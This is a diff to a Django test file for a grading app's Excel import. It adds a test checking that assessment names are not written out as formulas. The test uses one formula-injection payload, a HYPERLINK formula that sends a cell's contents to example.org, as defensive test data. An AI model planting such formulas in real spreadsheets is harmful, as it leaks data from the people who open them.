@@ -1,3 +1,4 @@
+import zipfile
 from decimal import Decimal
 from io import BytesIO
 
@@ -8,7 +9,8 @@ from django.urls import reverse
 from openpyxl import Workbook, load_workbook
 
 from accounts.models import User
-from curriculum.models import CourseOffering
+from curriculum.models import Assessment, CourseOffering
+from grading.imports import read_rows
 from grading.models import Grade
 from scoring.models import StudentPOScore
 
@@ -115,3 +117,15 @@ class ImportViewTests(TestCase):
         self.assertContains(response, "Import finished")
         scores = set(Grade.objects.filter(assessment__offering=self.offering).values_list("score", flat=True))
         self.assertEqual(scores, {Decimal("55"), Decimal("65")})
+
+    def test_template_writes_an_assessment_name_starting_with_equals_as_text(self):
+        """A name like =HYPERLINK(...) (e.g. from a syllabus) must not become an Excel formula."""
+        name = '=HYPERLINK("https://example.org/?d="&A2,"Quiz")'
+        Assessment.objects.filter(offering=self.offering, name="Project").update(name=name)
+        self.login()
+        response = self.client.get(reverse("grading:import_template", args=[self.offering.id]))
+        sheet_xml = zipfile.ZipFile(BytesIO(response.content)).read("xl/worksheets/sheet1.xml").decode()
+        self.assertNotIn("<f>", sheet_xml)
+        rows, error = read_rows("grades.xlsx", response.content)
+        self.assertIsNone(error)
+        self.assertEqual(sorted(rows[0]), sorted(["student_number", "Midterm", name]))
